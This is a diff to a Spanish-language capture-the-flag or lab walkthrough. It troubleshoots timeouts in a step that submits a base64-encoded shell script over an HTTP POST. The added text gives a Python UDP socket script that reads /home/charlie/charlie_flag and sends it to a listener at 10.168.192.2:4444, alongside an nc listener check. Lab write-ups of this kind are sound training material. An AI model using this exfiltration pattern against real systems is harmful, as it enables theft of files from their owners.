@@ -100,9 +100,28 @@ EOF
 httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 ```
 
-> Si da `ReadTimeout: timed out` con el listener confirmado corriendo (`sudo lsof -i :4444`
-> muestra el proceso `nc` ahí), no toques nada — reintentá el mismo `httpx` de nuevo sin cambiar
-> `ex.sh`. Nos pasó igual en Weak Firewall: es un hiccup transitorio del lab, no un problema real.
+> Si con el listener confirmado corriendo (`sudo lsof -i :4444` muestra el proceso `nc` ahí) esto
+> da `ReadTimeout: timed out` en **varios** intentos seguidos (no un hiccup aislado), el problema
+> probablemente es que `nc -u -w 3` tarda más en cerrarse de lo que espera el cliente `httpx` —
+> algunas implementaciones de `nc` en modo UDP no cierran apenas termina de mandar el archivo.
+> Reemplazar el `nc` por un socket Python que manda el archivo en un solo `sendto()` y cierra al
+> toque evita ese problema:
+>
+> ```bash
+> cat > ex.sh << 'EOF'
+> #!/bin/sh
+> python3 - << 'PY'
+> import socket
+> with open("/home/charlie/charlie_flag", "rb") as f:
+>     data = f.read()
+> s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+> s.sendto(data, ("10.168.192.2", 4444))
+> s.close()
+> PY
+> EOF
+>
+> httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+> ```
 
 ---
 
